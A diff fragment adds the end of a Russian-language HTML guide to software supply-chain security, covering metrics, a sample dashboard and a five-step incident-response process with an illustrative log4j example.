+- <strong>License compliance</strong> — соответствие лицензиям
+- <strong>Reproducible build rate</strong> — доля воспроизводимых сборок</p>
+<p><strong>Dashboard:</strong></p>
+<pre><code>CVE per release: 5 (target: &lt; 3)
+Time to patch: 2 days (target: &lt; 7 days)
+SBOM coverage: 95% (target: 100%)
+License compliance: 100%
+Reproducible build rate: 80% (target: 100%)
+</code></pre>
+<h3 id="20-incident-response-supply-chain">20. Incident response: что делать, если обнаружена уязвимость в supply chain</h3>
+<p><strong>Процесс:</strong>
+1. <strong>Detect</strong> — обнаружение (SCA, Snyk, Dependabot)
+2. <strong>Assess</strong> — оценка (severity, exploitability, impact)
+3. <strong>Mitigate</strong> — митигация (patch, rollback, WAF)
+4. <strong>Notify</strong> — уведомление (stakeholders, customers)
+5. <strong>Post-mortem</strong> — разбор (что произошло, как предотвратить)</p>
+<p><strong>Пример:</strong></p>
+<pre><code>CVE-2024-1234 (HIGH) in log4j 2.14.1
+Impact: RCE (Remote Code Execution)
+Mitigation: Upgrade to log4j 2.17.1
+Notification: All stakeholders
+Post-mortem: Add log4j to SCA, enable Dependabot
+</code></pre>
+</main>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/mermaid@11/dist/mermaid.min.js"></script>
+<script>
+  window.addEventListener('DOMContentLoaded',function(){
+    if(window.mermaid){mermaid.initialize({startOnLoad:true,theme:'default',securityLevel:'loose'});}
+  });
+</script>
+
+</body>
+</html>
